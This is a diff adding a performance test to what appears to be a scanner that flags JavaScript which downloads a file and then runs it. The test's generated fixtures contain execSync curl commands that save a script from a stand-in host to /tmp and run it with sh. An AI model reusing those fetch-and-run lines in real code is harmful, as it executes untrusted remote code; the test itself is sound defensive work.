@@ -241,6 +241,19 @@ test("many aliases take no longer than they should", () => {
   assert.ok(Date.now() - start < 5000);
 });
 
+test("a function that runs a file, with thousands of calls", async () => {
+  const start = Date.now();
+  const save = `cp.execSync("curl -o /tmp/x/a.sh https://x.invalid/a");\n`;
+  const runs = (last: string) => js(`${HEAD}${save}function run(file) { cp.spawnSync("sh", ["-x", file]); }\n${times(4000, (i) => `run("s${i}.sh");`)}\nrun("${last}");`);
+  const git = js(`${HEAD}${save}function git(a) { cp.spawnSync("git", a); }\n${times(12_000, (i) => `git(["add", "f${i}"]);`)}`);
+  const many = js(`${HEAD}${save}function run(file) { cp.spawnSync("sh", ["-x", file]); }\n${times(12_000, (i) => `run("s${i}.sh");`)}`);
+  const [hit, own, none, over] = await Promise.all([runs("/tmp/x/a.sh"), runs("own.sh"), git, many]);
+  assert.deepEqual([hit, own, none].map((r) => [r.unread.length, isDownload(r).length]), [[0, 1], [0, 0], [0, 0]]);
+  // Past the limit, the file counts as not read.
+  assert.deepEqual([over.unread.map((u) => u.reason), over.summary.grade], [["timeout"], "N/A"]);
+  assert.ok(Date.now() - start < 20_000);
+});
+
 test("hundreds of files that each save and run files", async () => {
   const start = Date.now();
   const files = (run: string) => Object.fromEntries(Array.from({ length: 700 }, (_, i) => [`m${i}.js`, `${HEAD}${times(20, (n) => `cp.execSync("curl -o /tmp/x/f${i}_${n}.sh https://x.invalid/a");`)}\ncp.execSync("${run} /tmp/x/f${(i + 1) % 700}_3.sh");`]));
